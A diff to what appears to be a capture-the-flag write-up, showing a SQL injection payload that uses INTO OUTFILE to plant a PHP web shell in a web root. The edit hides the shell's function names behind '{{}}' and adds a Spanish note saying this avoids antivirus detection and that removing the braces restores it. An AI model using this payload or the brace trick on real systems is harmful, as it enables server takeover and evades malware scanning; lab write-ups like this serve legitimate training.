@@ -264,10 +264,12 @@ SECURE_FILE_PRIV
 
 We notice the value is empty, meaning we can write and read files from any location.
 
-We upload the web shell:
+We upload the web shell (defanged below):
+
+> **Nota:** el payload de la web shell aparece ofuscado con `{{}}` (p. ej. `sys{{}}tem`) para evitar falsos positivos de antivirus. Elimina las `{{}}` para usarlo.
 
 ```sql
-admin') union select "",'<?php system($_REQUEST[0]); ?>', "", "" into outfile '/var/www/chattr-prod/shell.php'-- -
+admin') union select "",'<?php sys{{}}tem($_REQ{{}}UEST[0]); ?>', "", "" into outfile '/var/www/chattr-prod/shell.php'-- -
 ```
 
 We obtain the flag:
